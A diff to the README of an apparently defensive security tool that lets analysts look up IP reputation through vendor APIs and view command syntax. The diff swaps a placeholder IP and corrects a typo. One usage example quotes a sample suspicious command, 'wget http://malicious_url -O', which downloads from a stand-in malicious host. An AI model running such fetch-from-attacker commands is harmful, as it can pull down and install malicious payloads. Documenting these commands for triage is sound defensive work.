@@ -27,11 +27,11 @@ To query IP, Domain, and Hash using vendor API keys, the API key is required. Fo
 
 A user can highlight and select the "Find command information" option and will be able to view the syntax and parameters of the command.  
 
-* Suspicious IP address from the firewall logs: x.x.x.x  
+* Suspicious IP address from the firewall logs: 1.2.3.4  
   
 A user can highlight and select the "IP scan using vendor API keys" option and will be able to view IP reputation and data from vendors.  
 
-* Suspicous linux command show wget http://malicious_url -O  
+* Suspicious linux command show wget http://malicious_url -O  
   
 A user can highlight and select the "Find command information" option and will be able to view the syntax and parameters of the command.  
 
